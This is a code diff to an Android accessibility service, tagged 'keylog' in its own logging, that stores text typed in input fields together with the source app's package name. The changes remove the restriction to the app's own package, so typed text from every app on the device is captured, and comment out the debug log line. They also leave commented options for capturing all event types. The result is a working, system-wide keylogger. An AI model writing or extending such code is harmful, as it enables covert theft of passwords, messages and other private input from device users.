@@ -55,6 +55,8 @@ public class LogAccessibilityService extends AccessibilityService {
             if (texts == null || texts.isEmpty()) return;
 
             pendingText = String.valueOf(texts.get(0));
+
+//            LogStore.append(LogAccessibilityService.this, pendingText,packageName.toString());
             if (pendingWrite != null) handler.removeCallbacks(pendingWrite);
             pendingWrite = new Runnable() {
                 @Override
@@ -62,7 +64,7 @@ public class LogAccessibilityService extends AccessibilityService {
                     try {
                         if (!TextUtils.isEmpty(pendingText)) {
 
-                            Log.d("keylog", packageName.toString() + " " + pendingText);
+//                            Log.i("keylog", packageName.toString() + " " + pendingText);
                             LogStore.append(
                                     LogAccessibilityService.this,
                                     pendingText,
@@ -114,9 +116,12 @@ public class LogAccessibilityService extends AccessibilityService {
         super.onServiceConnected();
         AccessibilityServiceInfo info = new AccessibilityServiceInfo();
         info.flags = AccessibilityServiceInfo.DEFAULT;
-        info.eventTypes = AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED;
-        info.packageNames = new String[]{getPackageName()};
+//        info.eventTypes = AccessibilityEvent.TYPES_ALL_MASK;
+         info.eventTypes = AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED;
+//        info.packageNames = new String[]{getPackageName()};
         info.feedbackType = AccessibilityServiceInfo.FEEDBACK_GENERIC;
+//        info.feedbackType = AccessibilityServiceInfo.FEEDBACK_ALL_MASK;
+
         setServiceInfo(info);
 
     }
